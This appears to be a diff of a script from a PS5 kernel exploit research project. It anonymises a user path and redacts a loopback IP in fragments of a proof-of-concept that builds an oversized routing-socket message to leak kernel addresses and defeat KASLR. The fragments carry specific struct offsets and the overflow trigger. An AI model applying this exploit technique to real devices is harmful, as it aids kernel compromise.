@@ -48,7 +48,7 @@ else:
 if PHASE not in phases:
     raise SystemExit("PHASE must be one of %s (got %r)" % (", ".join(phases), PHASE))
 
-GAL = r"C:\Users\user\OneDrive\Documents\Default Project\ps5-1400-bench\galberik-userland\document\en\ps5"
+GAL = r"C:\Users\benso\OneDrive\Documents\Default Project\ps5-1400-bench\galberik-userland\document\en\ps5"
 RES = r"C:\ps5-derive\research-1400\exploit"
 OUT_ROOT = r"C:\ps5-derive\research-1400\web-recon"
 DST = os.path.join(OUT_ROOT, "document", "en", "ps5")
@@ -102,7 +102,7 @@ KASLR_PAYLOAD = r"""/*
  * Reproduces the proven MotoSquid 0x1f0/0x41 layout
  * (kernel-recon/KASLR_OFFSETS_POINTERS_GUIDE.md section 2a):
  *   rtm_msglen = 0x1f0, rtm_type = RTM_GET, rtm_addrs = 0x41 (DST|AUTHOR)
- *   RTA_DST    at +0x98: sa_len=0x58, AF_INET, 127.0.0.1   <- load-bearing
+ *   RTA_DST    at +0x98: sa_len=0x58, AF_INET, <redacted-ip>   <- load-bearing
  *   RTA_AUTHOR at +0xf0: sa_len=0xff, AF_INET6
  * sizeof(struct rt_msghdr) on this build is 0x98 (measured from a live reply),
  * not 92. The oversized DST sa_len is what makes the copy run long, so the
@@ -160,7 +160,7 @@ function poc_run() {
   write32(msg + 16, 0);            // rtm_pid (loopback delivers anyway)
   write32(msg + 20, 0x1234);       // rtm_seq (echoed; liveness check)
 
-  // RTA_DST: oversized sa_len drives the copy; 127.0.0.1 AF_INET
+  // RTA_DST: oversized sa_len drives the copy; <redacted-ip> AF_INET
   write8(msg + DST_OFF, 0x58);
   write8(msg + DST_OFF + 1, AF_INET);
   write16(msg + DST_OFF + 2, 0xaaaa);   // port (unused)
